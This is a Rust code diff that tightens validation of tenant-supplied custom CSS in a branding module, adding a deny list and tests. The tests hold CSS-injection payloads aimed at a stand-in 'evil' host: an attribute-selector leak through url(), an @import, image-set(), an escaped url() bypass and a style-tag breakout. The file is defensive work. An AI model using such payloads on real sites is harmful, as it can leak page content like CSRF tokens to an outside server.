@@ -112,9 +112,27 @@ impl Branding {
         }
         if let Some(css) = &self.custom_css {
             let lower = css.to_ascii_lowercase();
-            if css.len() > 64 * 1024 || lower.contains("</style") || lower.contains("<script") || lower.contains("javascript:") || lower.contains("expression(")
-            {
-                return Err("custom_css must be plain CSS (max 64 KiB, no markup or script)".into());
+            // No markup or script, and nothing that loads a resource: with
+            // url()/@import, attribute selectors can leak page content (for
+            // example a CSRF token) to another server. Backslash escapes are
+            // refused because they can spell any of these in disguise.
+            const FORBIDDEN: &[&str] = &[
+                "</style",
+                "<script",
+                "<!--",
+                "javascript:",
+                "expression(",
+                "url(",
+                "@import",
+                "image-set(",
+                "image(",
+                "element(",
+                "src(",
+                "-moz-binding",
+                "behavior:",
+            ];
+            if css.len() > 64 * 1024 || css.contains('\\') || css.contains('\0') || FORBIDDEN.iter().any(|f| lower.contains(f)) {
+                return Err("custom_css must be plain CSS (max 64 KiB, no markup, script, url(), @import, image-set() or backslash escapes)".into());
             }
         }
         if self.display_name.as_ref().is_some_and(|n| n.len() > 200) {
@@ -181,6 +199,17 @@ mod tests {
         assert_eq!(eff.theme.primary_color.as_deref(), Some("#e00"));
         assert_eq!(eff.theme.font_family.as_deref(), Some("Inter"));
         assert_eq!(eff.custom_css.as_deref(), Some("a{}\nb{}"));
+        for bad in [
+            "input[value^=a]{background:url(https://evil/a)}",
+            "@import 'https://evil/x.css';",
+            "a{background:image-set('https://evil/x' 1x)}",
+            "a{background:\\75rl(https://evil)}",
+            "</style><script>",
+        ] {
+            let b = Branding { custom_css: Some(bad.into()), ..Default::default() };
+            assert!(b.validate().is_err(), "{bad}");
+        }
+        assert!(Branding { custom_css: Some(".btn{border-radius:0;color:#123}".into()), ..Default::default() }.validate().is_ok());
         assert_eq!(eff.texts["en"]["login.title"], "Sign in to EMEA");
         assert_eq!(eff.texts["en"]["login.subtitle"], "Welcome");
     }
